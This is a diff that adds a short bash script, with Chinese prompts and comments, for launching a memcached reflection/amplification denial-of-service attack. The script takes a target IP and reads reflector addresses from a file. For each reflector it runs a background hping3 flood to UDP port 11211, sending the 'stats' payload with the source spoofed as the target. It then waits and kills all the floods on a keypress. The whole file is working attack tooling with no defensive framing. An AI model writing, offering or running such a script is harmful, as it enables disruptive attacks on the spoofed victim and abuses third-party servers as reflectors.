@@ -1,0 +1,27 @@
+#!/bin/bash
+
+read -p "请输入目标 IP 地址：" TARGET
+if [ -z "$TARGET" ]; then
+    echo "错误：未输入目标 IP 地址！"
+    exit 1
+fi
+
+echo "目标 IP 设置为：$TARGET"
+echo "开始从 getserver 文件读取反射源 IP..."
+
+if [ ! -f "getserver" ]; then
+    echo "错误：反射源文件 getserver 不存在！"
+    exit 1
+fi
+
+# 逐行读取反射源并后台运行 hping3
+while read -r reflector; do
+    echo "正在使用反射源 $reflector 攻击 $TARGET"
+    hping3 -2 -p 11211 --flood --rand-source -d 4 --data "stats" -a "$TARGET" "$reflector" &
+done < getserver
+
+echo "所有攻击线程已启动，按 Ctrl+C 终止脚本（或输入任意键强制退出）..."
+read -r  # 这里增加一个阻塞等待，让脚本停在这里，直到用户输入或按 Ctrl+C
+pkill hping3  # 如果用户输入任意键，就杀死所有后台的 hping3 进程
+echo "已终止所有攻击线程"
+
